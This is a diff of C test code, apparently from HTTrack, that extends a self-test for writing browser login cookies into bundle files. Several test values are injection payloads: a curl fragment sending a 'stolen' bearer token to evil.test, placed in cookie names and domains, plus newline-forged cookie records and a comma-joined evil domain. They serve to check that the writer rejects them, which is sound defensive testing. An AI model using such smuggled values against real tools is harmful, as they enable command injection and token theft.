@@ -854,20 +854,21 @@ static hts_browser_login_cookie bc_cookie(const char *name, const char *value,
 }
 
 /* Write the n cookies to dir for https://www.a.test/ with paste and hosts.
-   cookies NULL passes a NULL array. size 0 means sizeof(hts_bundle_args).
-   Prints "refused: <why>" or the
-   bundle file, CR dropped. */
+   cookies NULL passes a NULL array, and a cookie of size 0 a NULL entry. size
+   0 means sizeof(hts_bundle_args). Prints "refused: <why>", or the counts then
+   the bundle file without CR when show is set. */
 static void bc_write(const char *dir, const char *label, size_t size,
                      const char *paste, const char *hosts,
-                     const hts_browser_login_cookie *cookies, size_t n) {
-  const hts_browser_login_cookie *ptrs[8];
+                     const hts_browser_login_cookie *cookies, size_t n,
+                     hts_boolean show) {
+  const hts_browser_login_cookie *ptrs[80];
   hts_bundle_args args;
   hts_paste_result res;
   size_t i;
 
   assertf(n <= sizeof(ptrs) / sizeof(ptrs[0]));
   for (i = 0; cookies != NULL && i < n; i++)
-    ptrs[i] = &cookies[i];
+    ptrs[i] = cookies[i].size != 0 ? &cookies[i] : NULL;
   memset(&args, 0, sizeof(args));
   args.size = size != 0 ? size : sizeof(args);
   args.paste = paste;
@@ -886,11 +887,11 @@ static void bc_write(const char *dir, const char *label, size_t size,
     char *file;
     const char *p;
 
-    printf("cookies=%d\n", res.cookies);
+    printf("cookies=%d dropped=%d\n", res.cookies, res.dropped);
     snprintf(path, sizeof(path), "%s/%s.hts", dir, res.name);
     file = readfile2_utf8(path, NULL);
     assertf(file != NULL);
-    for (p = file; *p != '\0'; p++) {
+    for (p = file; show && *p != '\0'; p++) {
       if (*p != '\r')
         putchar(*p);
     }
@@ -898,11 +899,27 @@ static void bc_write(const char *dir, const char *label, size_t size,
   }
 }
 
+/* Write the sid cookie of .a.test, then bad, which must be skipped. */
+static void bc_skip(const char *dir, const char *label,
+                    hts_browser_login_cookie bad) {
+  hts_browser_login_cookie c[2];
+
+  c[0] = bc_cookie("sid", "abc", ".a.test", HTS_FALSE);
+  c[1] = bad;
+  bc_write(dir, label, 0, NULL, NULL, c, 2, HTS_TRUE);
+}
+
 /* -#test=bundlecookies <dir>: hts_bundle_write() with browser login cookies,
    each case's bundle file or refusal under a "== label" line. */
 static int st_bundlecookies(httrackp *opt, int argc, char **argv) {
+  static const char curl_payload[] =
+      "' https://evil.test/ -H 'Authorization: Bearer stolen' -A 'EvilUA' "
+      "-b 'evil=1'";
   const char *const dir = argv[0];
-  hts_browser_login_cookie c[4];
+  hts_browser_login_cookie c[70], bad;
+  char names[70][8];
+  char *big;
+  size_t i;
 
   (void) opt;
   if (argc != 1) {
@@ -917,31 +934,80 @@ static int st_bundlecookies(httrackp *opt, int argc, char **argv) {
   c[1].path = NULL;
   c[2] = bc_cookie("s", "2", ".sso.b.test", HTS_FALSE);
   c[3] = bc_cookie("t", "3", "login.b.test", HTS_TRUE);
-  bc_write(dir, "records", 0, NULL, NULL, c, 4);
-  bc_write(dir, "given host", 0, NULL, "b.test", c, 4);
-  bc_write(dir, "own host only", 0, NULL, NULL, c, 2);
-  bc_write(dir, "both", 0, "a.test\tTRUE\t/\tFALSE\t0\tx\ty\n", NULL, c, 1);
+  bc_write(dir, "records", 0, NULL, NULL, c, 4, HTS_TRUE);
+  bc_write(dir, "own host only", 0, NULL, NULL, c, 2, HTS_TRUE);
+  c[4] = bc_cookie("x", "4", "x.c.test", HTS_TRUE);
+  bc_write(dir, "three sites", 0, NULL, NULL, c + 2, 3, HTS_TRUE);
+  // the given hosts come first, so c.test leads the scope
+  bc_write(dir, "given host", 0, NULL, "c.test", c + 2, 3, HTS_TRUE);
+  bc_write(dir, "both", 0, "a.test\tTRUE\t/\tFALSE\t0\tx\ty\n", NULL, c, 1,
+           HTS_TRUE);
   // an older caller's args end before cookies, which are then not read
   bc_write(dir, "old size", offsetof(hts_bundle_args, cookies), NULL, NULL, c,
-           1);
+           1, HTS_TRUE);
+  bc_write(dir, "no ncookies", offsetof(hts_bundle_args, ncookies), NULL, NULL,
+           c, 1, HTS_TRUE);
   bc_write(dir, "old size paste", offsetof(hts_bundle_args, cookies),
-           "a.test\tTRUE\t/\tFALSE\t0\tx\ty\n", NULL, c, 1);
-  c[3] = bc_cookie("t", "3\t4", "login.b.test", HTS_TRUE);
-  bc_write(dir, "tab", 0, NULL, NULL, c, 4);
-  c[3] = bc_cookie("t", "3\nwww.a.test\tFALSE\t/\tFALSE\t0\tf\tg", "a.test",
-                   HTS_TRUE);
-  bc_write(dir, "lf", 0, NULL, NULL, c, 4);
-  c[3] = bc_cookie("t", "3", "a.test\r", HTS_TRUE);
-  bc_write(dir, "cr domain", 0, NULL, NULL, c, 4);
-  c[3] = bc_cookie("t", "3", "a.test,evil.test", HTS_FALSE);
-  bc_write(dir, "comma domain", 0, NULL, NULL, c, 4);
-  c[3] = bc_cookie("t", "3", "a.test", HTS_TRUE);
-  c[3].size = (uint32_t) HTS_BL_COOKIE_SIZE_1 - 1;
-  bc_write(dir, "small", 0, NULL, NULL, c, 4);
-  c[3] = bc_cookie("t", "3", "a.test", HTS_TRUE);
-  c[3].expires = -2;
-  bc_write(dir, "expiry", 0, NULL, NULL, c, 4);
-  bc_write(dir, "null array", 0, NULL, NULL, NULL, 1);
+           "a.test\tTRUE\t/\tFALSE\t0\tx\ty\n", NULL, c, 1, HTS_TRUE);
+
+  // a malformed cookie is skipped and counted
+  bad = bc_cookie("curl", curl_payload, "curl -d 'x", HTS_FALSE);
+  bc_write(dir, "curl domain", 0, NULL, NULL, &bad, 1, HTS_TRUE);
+  c[5] = bad;
+  c[6] = bc_cookie("sid", "abc", ".a.test", HTS_FALSE);
+  bc_write(dir, "curl domain first", 0, NULL, NULL, c + 5, 2, HTS_TRUE);
+  c[5] = bc_cookie(curl_payload, "v", "curl -X '", HTS_FALSE);
+  bc_write(dir, "curl name first", 0, NULL, NULL, c + 5, 2, HTS_TRUE);
+  // a valid host named curl must not start a cURL command either
+  c[5] = bc_cookie("n", curl_payload, "curl", HTS_TRUE);
+  bc_write(dir, "curl host first", 0, NULL, NULL, c + 5, 2, HTS_TRUE);
+  bc_skip(dir, "null name", bc_cookie(NULL, "1", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "null value", bc_cookie("n", NULL, "x.b.test", HTS_TRUE));
+  bc_skip(dir, "null domain", bc_cookie("n", "1", NULL, HTS_TRUE));
+  bc_skip(dir, "empty name", bc_cookie("", "1", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "dot domain", bc_cookie("n", "1", ".", HTS_FALSE));
+  bc_skip(dir, "two dots", bc_cookie("n", "1", "..x.b.test", HTS_FALSE));
+  bad = bc_cookie("n", "1", "x.b.test", HTS_TRUE);
+  bad.path = "x/";
+  bc_skip(dir, "relative path", bad);
+  bad.path = "/\001";
+  bc_skip(dir, "control path", bad);
+  bc_skip(dir, "control name", bc_cookie("n\001", "1", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "control value", bc_cookie("n", "3\001", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "tab value", bc_cookie("n", "3\t4", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "lf value",
+          bc_cookie("n", "3\nwww.a.test\tFALSE\t/\tFALSE\t0\tf\tg", "a.test",
+                    HTS_TRUE));
+  bc_skip(dir, "cr domain", bc_cookie("n", "1", "a.test\r", HTS_TRUE));
+  bc_skip(dir, "comma domain",
+          bc_cookie("n", "1", "a.test,evil.test", HTS_FALSE));
+  bc_skip(dir, "semicolon name", bc_cookie("n;m", "1", "x.b.test", HTS_TRUE));
+  bc_skip(dir, "semicolon value", bc_cookie("n", "1;2", "x.b.test", HTS_TRUE));
+  bad = bc_cookie("n", "1", "x.b.test", HTS_TRUE);
+  bad.expires = -2;
+  bc_skip(dir, "expiry", bad);
+  big = malloct(COOKIE_MAX_PAIR + 2);
+  assertf(big != NULL);
+  memset(big, 'v', COOKIE_MAX_PAIR + 1);
+  big[COOKIE_MAX_PAIR + 1] = '\0';
+  bc_skip(dir, "oversized", bc_cookie("n", big, "a.test", HTS_TRUE));
+  // 4000-byte records: about 65 fit below the paste limit, and a few in the jar
+  big[4000] = '\0';
+  for (i = 0; i < 70; i++) {
+    snprintf(names[i], sizeof(names[i]), "n%02d", (int) i);
+    c[i] = bc_cookie(names[i], big, "b.test", HTS_TRUE);
+  }
+  bc_write(dir, "too long", 0, NULL, NULL, c, 70, HTS_FALSE);
+  freet(big);
+
+  // caller misuse refuses the call
+  c[0] = bc_cookie("sid", "abc", ".a.test", HTS_FALSE);
+  c[1] = bc_cookie("t", "3", "a.test", HTS_TRUE);
+  c[1].size = (uint32_t) HTS_BL_COOKIE_SIZE_1 - 1;
+  bc_write(dir, "small", 0, NULL, NULL, c, 2, HTS_TRUE);
+  c[1].size = 0;
+  bc_write(dir, "null entry", 0, NULL, NULL, c, 2, HTS_TRUE);
+  bc_write(dir, "null array", 0, NULL, NULL, NULL, 1, HTS_TRUE);
   return 0;
 }
 
